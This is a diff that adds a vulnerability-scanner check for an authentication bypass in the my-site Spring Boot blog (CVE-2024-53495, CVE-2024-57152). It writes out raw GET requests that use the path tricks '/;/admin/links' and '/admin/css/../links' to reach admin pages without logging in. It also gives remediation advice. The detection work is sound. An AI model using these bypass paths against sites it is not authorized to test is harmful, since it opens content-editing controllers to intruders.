@@ -1,0 +1,122 @@
+# my-site cn.luischen.interceptor.BaseInterceptor. Reproduced on real builds: 63214dd answers both paths; 1f7525f
+# (May/June 2025 fixes, same interceptor as the current head) refuses the dot segments but still answers /;/.
+# Read-only GET of the link list. CVSS: NVD v3.1.
+uid: 8a2f4b61-3c5e-4d07-9a41-6f0b2e9d7c13
+name: "my-site administration access control bypass (CVE-2024-53495, CVE-2024-57152)"
+description: |
+  my-site (the Spring Boot blog by WinterChenS) protects /admin with an interceptor that compares the request
+  path as text, so a path the web server rewrites afterwards reaches the administration controllers without a
+  login (CVE-2024-53495, and CVE-2024-57152 after a first incomplete fix).
+
+  The test recognises the login page, checks that /admin/links is refused, then asks for the same read-only page
+  as /;/admin/links and as /admin/css/../links. It reports the site when the controller behind the page runs
+  (the server then fails while rendering the administration template for an anonymous visitor). Both requests
+  are GET requests of a list page: nothing is changed.
+category: auth-bypass
+cves: [CVE-2024-53495, CVE-2024-57152]
+cvss: 7.5
+severity: high
+confidence_base: 0.30
+tags: [my-site, spring-boot, blog, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-53495"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-57152"
+  - "https://github.com/WinterChenS/my-site/issues/88"
+  - "https://github.com/WinterChenS/my-site/issues/92"
+
+steps:
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {status: 0, body: ""}
+
+  - id: login-page
+    action: http_request
+    method: GET
+    path: "/admin/login"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: login
+
+  - id: identify
+    action: script
+    store_as: product
+    code: |
+      let b = if type_of(login.body) == "string" { login.body } else { "" };
+      login.status == 200 && b.contains("Login My Site</h3>") && b.contains("name=\"remeber_me\"")
+
+  - id: init-direct
+    action: set_var
+    var_name: direct
+    var_value: {banner: ""}
+
+  - id: init-matrix
+    action: set_var
+    var_name: matrix
+    var_value: {banner: ""}
+
+  - id: init-dots
+    action: set_var
+    var_name: dots
+    var_value: {banner: ""}
+
+  # Control: the admin page must be refused when asked for by its plain name.
+  - id: direct-request
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /admin/links HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\n\r\n"
+    timeout_secs: 15
+    condition: "product == true"
+    store_as: direct
+
+  - id: path-parameter-request
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /;/admin/links HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\n\r\n"
+    timeout_secs: 15
+    condition: "product == true"
+    store_as: matrix
+
+  - id: dot-segment-request
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /admin/css/../links HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\n\r\n"
+    timeout_secs: 15
+    condition: "product == true"
+    store_as: dots
+
+  - id: verdict
+    action: script
+    store_as: bypass
+    code: |
+      let d = if type_of(direct.banner) == "string" { direct.banner } else { "" };
+      let refused = egrep("^HTTP/1\\.[01] 302", d) != "" && egrep("^[Ll]ocation: [^\r\n]*/admin/login", d) != "";
+      let out = "";
+      if refused {
+        for r in [["/;/admin/links", matrix.banner], ["/admin/css/../links", dots.banner]] {
+          if out == "" && type_of(r[1]) == "string" && egrep("^HTTP/1\\.[01] 500", r[1]) != ""
+            && r[1].contains("class path resource [templates/admin/links.html]") {
+            out = "bypassed with " + r[0];
+          }
+        }
+      }
+      out
+
+  - id: admin-page-reached
+    action: match
+    source: bypass
+    pattern: '^bypassed with '
+    condition: 'bypass != ""'
+    on_match:
+      finding:
+        title: "Administration pages reachable without logging in"
+        description: "The login check on /admin can be skipped by changing how the path is written, so a visitor without an account reaches the administration controllers, including those that edit and delete content."
+        remediation: "No released version closes every path: reject requests whose path contains ';' or '..' at a reverse proxy, and restrict /admin to trusted addresses. In the code, decide on the servlet path the framework has normalised, or use Spring Security, and check the session in every administration controller."
+        confidence_delta: 0.60
+        qod: 97
+        evidence: "GET /admin/links redirects to the login page, but the administration controller ran when {{bypass}} without a session (it failed while rendering templates/admin/links.html)"
